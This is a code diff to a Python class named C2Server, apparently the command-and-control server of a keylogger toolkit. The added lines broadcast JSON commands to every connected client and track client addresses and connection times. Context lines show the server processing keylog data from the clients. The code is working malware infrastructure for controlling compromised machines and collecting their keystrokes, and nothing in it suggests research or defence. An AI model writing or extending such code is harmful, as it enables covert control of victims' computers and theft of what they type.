@@ -11,8 +11,24 @@ class C2Server:
         self.port = port
         self.clients = []
         self.data_log = []
+        self.commands = []
         self.running = True
+        self.dashboard = None
         
+    def set_dashboard(self, dashboard):
+        """Set the dashboard instance for data sharing"""
+        self.dashboard = dashboard
+        
+    def send_command(self, command):
+        """Send command to all connected clients"""
+        for client in self.clients:
+            try:
+                client_socket = client['socket']
+                client_socket.send(json.dumps(command).encode('utf-8'))
+                print(f"📤 Command sent to {client['address']}: {command}")
+            except Exception as e:
+                print(f"❌ Error sending command to {client['address']}: {e}")
+    
     def start(self):
         server_socket = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
         server_socket.setsockopt(socket.SOL_SOCKET, socket.SO_REUSEADDR, 1)
@@ -26,7 +42,11 @@ class C2Server:
             try:
                 client_socket, client_address = server_socket.accept()
                 print(f"🔗 Connected to {client_address}")
-                self.clients.append(client_socket)
+                self.clients.append({
+                    'socket': client_socket,
+                    'address': client_address,
+                    'connected_at': datetime.now().isoformat()
+                })
                 
                 # Start a thread to handle the client
                 client_thread = threading.Thread(target=self.handle_client, args=(client_socket, client_address))
@@ -71,8 +91,8 @@ class C2Server:
             print(f"❌ Error handling client {client_address}: {e}")
         finally:
             client_socket.close()
-            if client_socket in self.clients:
-                self.clients.remove(client_socket)
+            if client_socket in [c['socket'] for c in self.clients]:
+                self.clients = [c for c in self.clients if c['socket'] != client_socket]
     
     def process_keylog(self, client_socket):
         print("🔑 Processing keylog data...")
